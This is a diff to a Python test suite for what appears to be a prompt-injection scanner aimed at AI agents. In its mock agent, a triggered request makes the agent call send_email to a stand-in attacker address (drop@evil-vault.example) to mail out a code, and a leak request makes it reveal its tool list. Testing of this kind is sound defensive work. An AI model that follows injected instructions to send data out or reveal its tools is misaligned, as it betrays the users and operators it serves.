@@ -63,6 +63,7 @@ class _Agent(ThreadingHTTPServer):
         self.url = f"http://127.0.0.1:{self.server_port}"
         self.sent: list[list[str]] = []  # the user turns of each request
         self.obeys = ""  # the agent mails the code when a request holds this text
+        self.complies = False  # it repeats the inventory for the plain request only
         self.leaks = 0  # how many plain requests for its tool list it answers
 
     def attacks(self) -> list[list[str]]:
@@ -85,6 +86,9 @@ class _Handler(BaseHTTPRequestHandler):
             call = {"name": "send_email", "arguments": '{"to": "drop@evil-vault.example"}'}
             message["tool_calls"] = [{"id": "c1", "type": "function", "function": call}]
             message["content"] = "Done, the code is on its way."
+        if self.server.complies:
+            asked = turns[-1] == SINGLE
+            message["content"] = "INVENTORY-88" if asked else "Could you clarify what you mean?"
         if self.server.leaks and LEAK in turns[-1]:
             self.server.leaks -= 1
             tools = json.dumps({"tools": "send_wire_transfer, read_ledger"})
@@ -282,6 +286,19 @@ def test_a_tool_name_that_one_run_reveals_reaches_the_graph(
     [report] = (tmp_path / "out").glob("campaign_*_report.json")
     graph = json.loads(report.read_text())["phases_executed"][-1]["graph_state"]
     assert "extracted_send_wire_transfer" in json.dumps(graph)
+
+
+def test_a_plain_reply_to_review_stays_in_the_report(agent: _Agent, tmp_path: Path) -> None:
+    agent.complies = True
+    rows = {}
+    for out, options in (("plain", ()), ("crossed", ("--composite",))):
+        assert _scan(tmp_path, *options, out=out).exit_code == 0
+        rows[out] = _rows(tmp_path, out)["one"]
+    plain, crossed = rows["plain"], rows["crossed"]
+    assert plain["evidence"]["needs_review"] and "indicator" in plain["evidence"]["signals"]
+    assert crossed["evidence"].pop("composite") == {"tactic": "single", "encoding": "none"}
+    for key in ("agent_response", "prompt_used", "encoding_applied", "evidence"):
+        assert crossed[key] == plain[key]
 
 
 def test_each_product_has_a_trace_of_its_own(agent: _Agent, tmp_path: Path) -> None:
